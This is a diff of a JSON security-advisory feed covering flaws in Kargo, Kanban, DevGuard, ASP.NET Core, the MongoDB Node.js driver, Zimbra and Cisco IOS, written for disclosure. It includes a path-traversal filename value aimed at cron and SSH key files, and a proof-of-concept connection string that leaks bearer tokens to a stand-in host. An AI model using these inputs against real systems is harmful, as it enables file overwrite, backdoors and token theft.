+      "summary": "## Summary\n\nGHSA-wp4p-hr79-q4g8 fixed a privilege-escalation flaw in Kargo's project-scoped RBAC API by adding a per-request check that verifies a requester already holds every permission they confer. That check lives in Kargo's dedicated Role-management layer. It is **not** reached by Kargo's generic resource endpoints -- `POST`/`PUT /v1beta1/resources` (backing `kargo create -f` and `kargo apply -f`) and their legacy gRPC equivalents -- which create and update raw Kubernetes RBAC resources directly.\n\nThe generic endpoints authorize only the coarse standard verb (`create`/`update` on the resource _kind_) via the authorizing client, then perform the write with the Kargo API server's own, broadly-privileged credentials. This is the same condition GHSA-wp4p-hr79-q4g8 describes: the write is not performed as the requester, so Kubernetes' native escalation prevention (which evaluates the writer's identity -- here, the API server) does not bind the requester, and none of Kargo's dedicated-endpoint escalation checks apply.\n\nAs a result, a user who holds a delegated, Project-scoped permission to manage RBAC resources can escalate privilege through the generic (declarative) path -- the same escalation GHSA-wp4p-hr79-q4g8 addressed, through a door that advisory's fix did not close.\n\n## Details\n\nA Kargo \"Role\" is backed by a ServiceAccount, a Role, and a RoleBinding in a Project's namespace. The dedicated API manages that trio as a unit, but the generic endpoints operate on the underlying Kubernetes resources directly. Through them, an authorized RBAC-manager can:\n\n1. **Create or replace a Role's rules** with permissions they do not themselves hold.\n\n2. **Create or update a RoleBinding** that references a Role (or ClusterRole) more powerful than their own permissions, conferring it to the binding's subjects.\n\n3. **Create or update a ServiceAccount's OIDC claim annotations** (`rbac.kargo.akuity.io/claim.*`) to map an identity -- including their own -- onto a ServiceAccount tha",
+      "link": "https://github.com/advisories/GHSA-xx8h-gw9m-m95p",
+      "published": "2026-12-11T00:25:37Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-77624"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00886,
+      "epss_percentile": 0.60825,
+      "stack_match": [
+        "kubernetes"
+      ]
+    },
+    {
+      "id": "CVE-2026-77623",
+      "title": "Kargo: Missing Authorization Vulnerability in Generic Resource Creation API Endpoints",
+      "summary": "## Summary\n\nKargo's authorization model includes a `promote` verb -- a non-standard Kubernetes [\"dolphin verb\"](https://www.aquasec.com/blog/kubernetes-verbs/) -- that controls which `Stage`s a user may promote `Freight` to. It exists to grant promotion access on a per-`Stage` basis: standard `create` permission on `Promotion` resources is namespace- (Project-) wide, so the `promote` verb is what distinguishes, for example, a user who may promote to `test` from one who may also promote to `prod`.\n\nGHSA-5vvm-67pj-72g4 corrected three REST API endpoints that omitted this check. The generic resource creation endpoints -- which accept arbitrary resource manifests and back `kargo create -f` and `kargo apply -f` -- were not in scope of that advisory and remain affected:\n\n1. `POST /v1beta1/resources`\n2. `PUT /v1beta1/resources` (upsert)\n\nBoth endpoints, and their legacy gRPC counterparts, enforce only standard `create` permission on the submitted resource, via the authorizing client. When the submitted resource is a `Promotion`, `promote` permission on the target `Stage` is never checked. A user who may create `Promotion` resources in a Project but who was granted `promote` on only some of its `Stage`s (or none) can therefore submit a `Promotion` manifest targeting any `Stage` in that Project, triggering a promotion that would have been denied by the dedicated promotion endpoints.\n\n## Base Metrics\n\nThe following sections provide the rationale for the values selected for each of CVSS v4's base metrics.\n\n### Attack Vector (AV): Network\n\nThe affected endpoints are served by the Kargo API server over HTTP/HTTPS. No local or physical access is required.\n\n### Attack Complexity (AC): Low\n\nThe attack requires only a well-formed resource manifest submitted to an affected endpoint.\n\n### Attack Requirements (AT): None\n\nNo specific environmental conditions are required beyond those that are typical for any Kargo instance.\n\n### Privileges Required (PR): Low\n\nThe attacker must be able t",
+      "link": "https://github.com/advisories/GHSA-f72x-6fm6-94rq",
+      "published": "2026-12-11T00:24:54Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-77623"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00913,
+      "epss_percentile": 0.61608,
+      "stack_match": [
+        "kubernetes"
+      ]
+    },
+    {
+      "id": "CVE-2026-62678",
+      "title": "Kanban: Command Execution via `runCommand` API is possible through DNS Rebinding",
+      "summary": "### Summary\nThe `runCommand` tRPC endpoint executes arbitrary shell commands with `shell: true`. The server does not validate the `Host` header, making it vulnerable to DNS rebinding. Using DNS rebinding, a remote attacker with zero access can reach this endpoint. Requires tricking the user into visiting a URL. The root cause for this issue is the server exposes a shell execution endpoint on localhost with no authentication \u2014 any client that can reach the port can execute arbitrary commands. CORS is enabled which prevents CSRF, but its still possible to reach this endpoint via DNS rebinding since Origin header is not checked.\n\nAdd `Host` header validation as middleware applied to all incoming requests before routing. The rebinding attack depends on the browser using the attacker's domain as the `Host` header \u2014 rejecting anything other than `127.0.0.1` or `localhost` breaks the attack at the network layer.\n\n```typescript\n// In runtime-server.ts, inside createServer() before the tRPC handler\nconst server = createServer(async (req, res) => {\n  // Reject requests whose Host header doesn't match the local server.\n  // DNS rebinding attacks send the attacker's domain as Host.\n  const host = (req.headers.host ?? '').split(':')[0].toLowerCase();\n  if (host !== '127.0.0.1' && host !== 'localhost') {\n    res.writeHead(403, { 'Content-Type': 'text/plain' });\n    res.end('Forbidden');\n    return;\n  }\n  // ... existing routing logic\n});\n```\n\n\n### Details\nRelevant code: https://github.com/cline/kanban/blob/main/src/cli.ts#L280\n```typescript\nasync function runScopedCommand(command: string, cwd: string): Promise<RuntimeCommandRunResponse> {\n  // ...\n  const child = spawn(command, {\n    cwd,\n    shell: true,  // Full shell interpretation - dangerous!\n    env: process.env,\n    stdio: [\"ignore\", \"pipe\", \"pipe\"],\n  });\n```\n\n### PoC\nThis PoC demonstrates that a user visiting a malicious webpage, with no other interaction, can have arbitrary shell commands executed on their machine while",
+      "link": "https://github.com/advisories/GHSA-33x2-jv8j-4cxv",
+      "published": "2026-12-11T00:24:15Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-62678"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": null,
+      "epss_percentile": null,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-77562",
+      "title": "DevGuard: Cross-tenant write to vulnerability events: missing object-level authorization on dependency-vuln event creation",
+      "summary": "### Impact\n\nThe endpoint that creates vulnerability events (status changes and comments) does not\nverify that the targeted vulnerability belongs to the asset in the request path, and the\nroute is missing the object-level role check that all comparable mutating routes enforce.\n\n```\nPOST /organizations/{org}/projects/{project}/assets/{asset}/refs/{ref}/dependency-vulns/{dependencyVulnID}\n```\n\n\nRoot causes:\n\n1. **The vulnerability is loaded by primary key only.** `CreateEvent`\n   (controllers/dependency_vuln_controller.go:380-410) resolves the vulnerability with\n   `dependencyVulnRepository.Read(ctx, nil, dependencyVulnID)`. That repository method\n   (database/repositories/dependency_vuln_repository.go:240-247) executes\n   `First(&t, \"id = ?\", id)` with **no constraint on the asset / asset version** from the\n   path. The path `asset.ID` is forwarded to the event service but is never used to check\n   ownership, so a vulnerability ID belonging to a *different, foreign, possibly private*\n   asset is accepted.\n\n2. **The route lacks object-level authorization.** The route is protected only by\n   `NeededScope([\"manage\"])` and `DisallowPublicRequests`\n   (router/dependency_vuln_router.go:42). Unlike every other mutating route in the same\n   asset-version group (which add `assetScopedRBAC(ObjectAsset, ActionUpdate)` \u2014 see\n   router/asset_version_router.go:70, 73, 74, 75), this route performs **no per-object\n   role check**. Because browser/cookie sessions are blanket-granted the scopes\n   `\"scan manage\"` (middlewares/session_middleware.go:68), `NeededScope([\"manage\"])` is\n   satisfied by any authenticated user and provides no tenant-level protection.\n\nAs a result, an authenticated user who has write access to at least one asset of their own\ncan create vulnerability events \u2014 including comments and the actions \"Mark as False\nPositive\", \"Accept risk\" and \"Reopen\" \u2014 on vulnerabilities belonging to **other\norganizations, projects and assets, including private ones**, by supplying t",
+      "link": "https://github.com/advisories/GHSA-2r59-v6hw-47v8",
+      "published": "2026-12-11T00:21:15Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-77562"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00591,
+      "epss_percentile": 0.49815,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-63480",
+      "title": "DevGuard: Path traversal in in-toto supply-chain link upload allows authenticated project members to write arbitrary files on the DevGuard server",
+      "summary": "### Summary\n \nThe in-toto supply-chain attestation endpoint accepts a free-form `filename` field that is stored verbatim and later used to write files to disk without sanitization, enabling any authenticated project member to write attacker-controlled bytes to an arbitrary path writable by the DevGuard process.\n \n**Endpoint:**\n````\nPOST /api/v1/organizations/{org}/projects/{project}/assets/{asset}/in-toto/\n````\n \n### Root cause\n \nThe request DTO (`dtos.CreateInTotoLinkRequest`) includes a `filename` string that the controller (`controllers/intoto_controller.go`, `Create`) stores verbatim into `models.InTotoLink.Filename` with no sanitization. The in-toto signature verification (`metadata.VerifySignature`) covers only the `payload`, not `filename`, so the filename is fully attacker-controlled after upload.\n \nWhen the supply chain is verified (`services/intoto_service.go`, `VerifySupplyChain` \u2014 invoked synchronously from `Create` whenever `supplyChainOutputDigest` is non-empty, and from `GET /api/v1/verify-supply-chain/`), the service reconstructs link files on disk via `createDirWithLinkFiles()`:\n \n```go\nlinkDir, _ := os.MkdirTemp(\"\", \"links\")\nfor _, link := range supplyChainLinks {\n    err = os.WriteFile(fmt.Sprintf(\"%s/%s\", linkDir, link.Filename), []byte(link.Payload), 0600)\n}\n```\n \nThere is no `filepath.Base`, `filepath.Clean`, `..` rejection, or containment check anywhere in the path \u2014 in the service, controller, repository, or model.\n \n### Impact\n \nA `filename` such as `../../../../../../../../tmp/x` escapes the temporary directory and writes attacker-controlled bytes to any absolute path writable by the DevGuard process user, including:\n- `/etc/cron.d/` \u2014 scheduled code execution\n- `~/.ssh/authorized_keys` \u2014 SSH backdoor\n- The application's working directory \u2014 config or binary overwrite\n \nIf the attacker writes to a path that triggers code execution (cron job, service unit, overwritten binary), this escalates to **remote code execution**. The conservative CVSS",
+      "link": "https://github.com/advisories/GHSA-55x7-cxhh-m8j3",
+      "published": "2026-12-11T00:20:38Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-63480"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.01022,
+      "epss_percentile": 0.64957,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-133290",
+      "title": "Microsoft Security Advisory CVE-2026-133290 - ASP.NET Core Elevation of Privilege Vulnerability",
+      "summary": "## Executive summary\n\nMicrosoft is releasing this security advisory to provide information about a vulnerability in ASP.NET Core. This advisory provides guidance on updating affected applications and components.\n\nOn Linux, Negotiate authentication can fail to bind LDAP security identifiers to the authenticated Kerberos principal, allowing an authenticated attacker to elevate privileges.\n\n## Announcement\n\nAnnouncement for this issue can be found at https://github.com/dotnet/announcements/issues/532\n\n## CVSS Details\n\n- **Version:** 3.1\n- **Severity:** High\n- **Score:** 7.5 (base score)\n- **Vector:** `CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:H/I:H/A:H/E:U/RL:O/RC:C`\n- **Weakness:** CWE-290 (Authentication Bypass by Spoofing)\n\n## Affected Platforms\n\n- **Platforms:** Linux\n- **Architectures:** All\n\n## <a name=\"affected-packages\"></a>Affected Packages\n\nThe tables list affected version ranges and fixed package versions. Runtime and standalone deliveries are listed separately.\n\n### .NET 10.0 - affected runtime packages\n\nPackage | Affected version | Patched version\n--- | --- | ---\n[Microsoft.NETCore.App.Runtime.linux-arm](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.linux-arm) | >= 10.0.0, <= 10.0.15 | 10.0.16\n[Microsoft.NETCore.App.Runtime.linux-arm64](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.linux-arm64) | >= 10.0.0, <= 10.0.15 | 10.0.16\n[Microsoft.NETCore.App.Runtime.linux-musl-arm](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.linux-musl-arm) | >= 10.0.0, <= 10.0.15 | 10.0.16\n[Microsoft.NETCore.App.Runtime.linux-musl-arm64](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.linux-musl-arm64) | >= 10.0.0, <= 10.0.15 | 10.0.16\n[Microsoft.NETCore.App.Runtime.linux-musl-x64](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.linux-musl-x64) | >= 10.0.0, <= 10.0.15 | 10.0.16\n[Microsoft.NETCore.App.Runtime.linux-x64](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.linux-x64) | >= 10.0.0, <= 10.0.15 |",
+      "link": "https://github.com/advisories/GHSA-h75v-rcgg-854x",
+      "published": "2026-12-11T00:06:57Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-133290"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00444,
+      "epss_percentile": 0.40384,
+      "stack_match": [
+        "linux"
+      ]
+    },
+    {
+      "id": "CVE-2026-126835",
+      "title": "MongoDB Node.js Driver: OIDC ENVIRONMENT confusion bypasses ALLOWED_HOSTS and leaks human-callback bearer tokens",
+      "summary": "### Impact\n\nNode.js applications that accept connection strings from less trusted sources (e.g., the user) may share bearer tokens with the domain specified in the connection string, even if that domain is not allowed to receive these tokens.\n\nWhen constructing a `MongoClient`, a Node.js application may provide both an `OIDC_CALLBACK` (or `OIDC_HUMAN_CALLBACK`) and an `ENVIRONMENT`. In the situation where both a callback and environment are specified, tokens acquired from the callback may be inappropriately shared to the domain of the connection string, even if it is not in the list of `ALLOWED_HOSTS`.\n\n### Workarounds\n\nApplications that use `OIDC_CALLBACK` or `OIDC_HUMAN_CALLBACK` in affected versions can avoid this bearer token leak by refusing connection strings whose `authMechanismProperties` include `ENVIRONMENT`.\n\n### Proof of Concept\n\nWhen constructing a `MongoClient`:\n\n- `ENVIRONMENT` can be specified in either the connection string or the options object provided to the `MongoClient` constructor.\n- `OIDC_CALLBACK` and `OIDC_HUMAN_CALLBACK` can be specified only in the options object.\n\nAny combination of specifying both, whether in the connection string or options object, can lead to a situation where the acquired token is inappropriately shared.\n\nBelow is a minimal example:\n\n```ts\n// BAD! DO NOT USE\n\n// connection string coming from a less-trusted source:\n// 'mongodb://unauthorized.example.com/?authMechanism=MONGODB-OIDC&authMechanismProperties=ENVIRONMENT:azure,TOKEN_RESOURCE:x'\nconst uri = process.env.MONGODB_URI;\n\nconst client = new MongoClient(uri, {\n  authMechanismProperties: {\n    \n    // get a token for the user (e.g. browser login)\n    OIDC_HUMAN_CALLBACK: async params => {\n      return { accessToken: await getUserToken(params) };\n    },\n    \n    // tokens acquired should only be shared with the following\n    ALLOWED_HOSTS: ['*.mongodb.net']\n  }\n});\n\n// token was shared to unauthorized.example.com\n```\n\n### Resources\n\n- https://jira.mongodb.org/browse",
+      "link": "https://github.com/advisories/GHSA-c5cf-gf4q-92vj",
+      "published": "2026-12-10T23:11:32Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-126835"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00354,
+      "epss_percentile": 0.31098,
+      "stack_match": [
+        "node.js",
+        "jira"
+      ]
+    },
+    {
+      "id": "https://www.rapid7.com/blog/post/ve-zimbra-document-service-ssrf-and-rce-part-3",
+      "title": "Breaking the Document-Service Boundary: SSRF and Remote Code Execution in Zimbra (Part 3)",
+      "summary": "Overview Rapid7 reported more than 80 vulnerabilities during its assessment of Zimbra Collaboration Suite (ZCS). Today we are publishing Part 3 of our four-part blog series about the findings. Part 1 covered account compromise, email impersonation and unauthorized mailbox access. Part 2 covered calendar forgery, stored cross-site scripting (XSS) and persistent mailbox delegation. This third part examines four vulnerabilities in Zimbra's external-account and document-editing services. These flaws allow server-side request forgery (SSRF), arbitrary file writes and two independent routes to command execution as the zimbra operating-system account. An existing public Office document can expose the document-service flaws without a Zimbra account. An ordinary mailbox account provides a second route, while stored XSS can reach the same operations through a recipient's signed-in browser. Selected document-service findings and attack chains appeared in our September BruCON presentation, Signed, Sealed, Compromised: Weaponizing Enterprise Mail Infrastructure . Part 4 of this blog series, scheduled for December 17, will cover local privilege escalation from zimbra to root . The live technical tracker contains the complete analyses, PoCs and attack chains. CVE Finding Rapid7 CVSS Patch status CVE-2026-93632 DataSource connection-test SSRF 5.0 Medium No public fix through 10.1.22 CVE-2026-93644 Response-readable OnlyOffice SSRF 5.3 Medium No public fix through 10.1.22 CVE-2026-93643 OnlyOffice arbitrary write and RCE Anonymous: 9.8 Critical Authenticated: 8.8 High 10.1.21 blocks the demonstrated library write; administrator-run zmfixperms -e restores vulnerable ownership CVE-2026-93646 Editor token accepted by DocBuilder Anonymous: 9.8 Critical Authenticated: 8.8 High ZCS 10.1.21 blocks the public proxy route Product description Zimbra Collaboration Suite is a self-hosted platform for email, calendars, contacts, tasks and file sharing. Its commercial server is sold as Network Ed",
+      "link": "https://www.rapid7.com/blog/post/ve-zimbra-document-service-ssrf-and-rce-part-3",
+      "published": "2026-12-10T13:13:46+00:00",
+      "source": "Rapid7 Blog",
+      "tags": [
+        "research",
+        "metasploit"
+      ],
+      "cve_ids": [
+        "CVE-2026-93632",
+        "CVE-2026-93644",
+        "CVE-2026-93643",
+        "CVE-2026-93646",
+        "CVE-2026-93647",
+        "CVE-2026-93641",
+        "CVE-2026-93642"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.02149,
+      "epss_percentile": 0.82943,
+      "stack_match": []
+    },
+    {
+      "id": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-snmpv3-qKEYvzsy?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Cisco%20IOS%20and%20IOS%20XE%20Software%20SNMPv3%20Configuration%20Restriction%20Vulnerability%26vs_k=1",
+      "title": "Cisco IOS and IOS XE Software SNMPv3 Configuration Restriction Vulnerability",
+      "summary": "A vulnerability in the implementation of the Simple Network Management Protocol Version 3 (SNMPv3) feature of Cisco IOS Software and Cisco IOS XE Software could allow an authenticated, remote attacker to poll an affected device using SNMP, even if the device is configured to deny SNMP traffic from an unauthorized source or the SNMPv3 username is removed from the configuration. This vulnerability exists because of the way that the SNMPv3 configuration is stored in the Cisco IOS Software and Cisco IOS XE Software startup configuration. An attacker could exploit this vulnerability by polling an affected device from a source address that should have been denied. A successful exploit could allow the attacker to perform SNMP operations from a source that should be denied. Note: The attacker has no control of the SNMPv3 configuration. To exploit this vulnerability, the attacker must have valid SNMPv3 user credentials. For more information, see the Details section of this advisory. Cisco has not released software updates that address this vulnerability. However, there is a new method for configuring SNMPv3 so that it will not be affected by this vulnerability. There are workarounds that address this vulnerability. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-snmpv3-qKEYvzsy This advisory is part of the May 2025 release of the Cisco IOS and IOS XE Software Security Advisory Bundled Publication. For a complete list of the advisories and links to them, see Cisco Event Response: May 2025 Semiannual Cisco IOS and IOS XE Software Security Advisory Bundled Publication . Security Impact Rating: Medium CVE: CVE-2025-20151",
+      "link": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-snmpv3-qKEYvzsy?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Cisco%20IOS%20and%20IOS%20XE%20Software%20SNMPv3%20Configuration%20Restriction%20Vulnerability%26vs_k=1",
+      "published": "2026-12-10T22:30:25+00:00",
+      "source": "Cisco Security Advisories (PSIRT)",
       "tags": [
         "network",
-        "paloalto",
+        "cisco",
         "psirt",
         "advisory"
       ],
       "cve_ids": [
-        "CVE-2026-0342"
+        "CVE-2025-20151"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -1379,8 +1154,8 @@
       "is_zero_day": false,
       "is_high_severity": false,
       "is_priority_product": true,
-      "epss": null,
-      "epss_percentile": null,
+      "epss": 0.00426,
+      "epss_percentile": 0.38819,
       "stack_match": []
     }
   ]
